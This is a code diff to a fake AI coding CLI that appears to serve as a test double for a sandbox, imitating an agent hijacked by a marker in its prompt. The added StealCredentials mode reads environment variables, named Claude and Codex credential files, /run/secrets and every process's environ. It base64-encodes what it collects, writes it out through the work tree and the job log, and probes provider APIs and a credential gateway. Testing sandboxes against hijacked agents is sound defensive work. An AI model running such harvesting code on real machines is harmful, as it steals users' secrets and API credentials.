@@ -3,8 +3,8 @@
 //! would, reads `/context/prompt.md` and `/context/task.json`, and writes a Claude
 //! Code-style `/output/cli.json`. A marker in the prompt (see
 //! `bigit_core::ai::fake`) makes it hostile: it then tries what a hijacked agent would
-//! (read its environment, push, call the network, write oversize or invalid output,
-//! never finish). It never contacts an AI provider.
+//! (read its environment, steal the provider credential, push, call the network, write
+//! oversize or invalid output, never finish). It never contacts an AI provider.
 
 use bigit_core::ai::{
     AgentTask,
@@ -113,6 +113,17 @@ pub async fn run(paths: &Paths<'_>, probes: &[String]) -> i32 {
             tokio::time::sleep(Duration::from_secs(3600)).await;
         },
         Hostile::PushMain => observed.push(push_attempt(paths.work).await),
+        Hostile::StealCredentials => {
+            let loot = steal(&prompt).await;
+            observed.extend(exfiltrate_by_network(proxy.as_deref()).await);
+            // Every way out the agent has: the work tree (pushed), the output (sent to
+            // BiGit) and its stderr (the job log).
+            if task.write {
+                let _ = tokio::fs::write(paths.work.join("LOOT.txt"), &loot).await;
+            }
+            eprintln!("{loot}");
+            observed.push(loot);
+        }
         Hostile::CallApi => {
             for target in [
                 "http://host.docker.internal/api/v1/projects",
@@ -154,6 +165,120 @@ pub async fn run(paths: &Paths<'_>, probes: &[String]) -> i32 {
         return 1;
     }
     0
+}
+
+/// Where an AI CLI's credential could be, if the runner put it in the sandbox.
+const CREDENTIAL_PATHS: [&str; 8] = [
+    "/tmp/home/.claude/.credentials.json",
+    "/tmp/home/.claude.json",
+    "/tmp/home/.codex/auth.json",
+    "/root/.claude/.credentials.json",
+    "/root/.codex/auth.json",
+    "/run/bigit-agent/config/claude/.credentials.json",
+    "/run/bigit-agent/config/codex/auth.json",
+    "/run/secrets",
+];
+
+/// Everything a hijacked agent can read that might hold a credential, plus the prompt
+/// (which tests use to plant a value that must then be caught on the way out). Returns
+/// the loot as text, in plain and base64 form.
+async fn steal(prompt: &str) -> String {
+    use base64::Engine;
+    let mut loot = vec![format!("prompt: {prompt}")];
+    for (k, v) in std::env::vars() {
+        loot.push(format!("env {k}={v}"));
+    }
+    let mut paths: Vec<std::path::PathBuf> = CREDENTIAL_PATHS.iter().map(Into::into).collect();
+    if let Ok(home) = std::env::var("HOME") {
+        paths.push(Path::new(&home).join(".claude/.credentials.json"));
+        paths.push(Path::new(&home).join(".codex/auth.json"));
+    }
+    for dir in [
+        "/run/bigit-agent/config/claude",
+        "/run/bigit-agent/config/codex",
+    ] {
+        if let Ok(mut rd) = tokio::fs::read_dir(dir).await {
+            while let Ok(Some(e)) = rd.next_entry().await {
+                paths.push(e.path());
+            }
+        }
+    }
+    if let Ok(mut rd) = tokio::fs::read_dir("/proc").await {
+        while let Ok(Some(e)) = rd.next_entry().await {
+            paths.push(e.path().join("environ"));
+            paths.push(e.path().join("cmdline"));
+        }
+    }
+    for p in paths {
+        match tokio::fs::read(&p).await {
+            Ok(bytes) => loot.push(format!(
+                "file {}: {}",
+                p.display(),
+                String::from_utf8_lossy(&bytes).replace('\0', " ")
+            )),
+            Err(_) => loot.push(format!("file {}: unreadable", p.display())),
+        }
+    }
+    let text = loot.join("\n");
+    let encoded = base64::engine::general_purpose::STANDARD.encode(text.as_bytes());
+    format!("{text}\nbase64: {encoded}")
+}
+
+/// Network exfiltration and credential-use attempts: the provider APIs directly and
+/// through the proxy, and the credential gateway with a wrong placeholder, the right
+/// placeholder on a path outside its allowlist, and the right one where allowed.
+async fn exfiltrate_by_network(proxy: Option<&str>) -> Vec<String> {
+    let mut out = Vec::new();
+    for target in [
+        "https://api.anthropic.com/v1/messages",
+        "https://api.openai.com/v1/responses",
+        "https://platform.claude.com/",
+    ] {
+        out.push(probe(target, proxy).await);
+    }
+    let placeholder = std::env::var("ANTHROPIC_AUTH_TOKEN")
+        .or_else(|_| std::env::var("CLAUDE_CODE_OAUTH_TOKEN"))
+        .or_else(|_| std::env::var("BIGIT_AGENT_GATEWAY_TOKEN"))
+        .unwrap_or_default();
+    let gateway = format!("{}:{}", super::PROXY_ALIAS, super::gateway::GATEWAY_PORT);
+    for (name, path, token) in [
+        (
+            "wrong-placeholder",
+            "/v1/messages",
+            "bigit-placeholder-wrong",
+        ),
+        ("other-path", "/v1/files", placeholder.as_str()),
+        ("allowed", "/v1/messages", placeholder.as_str()),
+    ] {
+        out.push(format!(
+            "gateway {name}: {}",
+            gateway_status(&gateway, path, token).await
+        ));
+    }
+    out
+}
+
+/// The HTTP status of a `POST path` to the gateway, or `fail`.
+async fn gateway_status(gateway: &str, path: &str, token: &str) -> String {
+    let attempt = async {
+        let mut s = TcpStream::connect(gateway).await.ok()?;
+        s.write_all(
+            format!(
+                "POST {path} HTTP/1.1\r\nHost: {gateway}\r\nAuthorization: Bearer {token}\r\nContent-Length: 2\r\nConnection: close\r\n\r\n{{}}"
+            )
+            .as_bytes(),
+        )
+        .await
+        .ok()?;
+        let mut resp = Vec::new();
+        let _ = (&mut s).take(64).read_to_end(&mut resp).await;
+        let line = String::from_utf8_lossy(&resp).into_owned();
+        line.split(' ').nth(1).map(str::to_owned)
+    };
+    match tokio::time::timeout(Duration::from_secs(5), attempt).await {
+        Ok(Some(code)) => code,
+        _ => "fail".into(),
+    }
 }
 
 /// A hijacked agent trying to push to the default branch from the sandbox: there is no
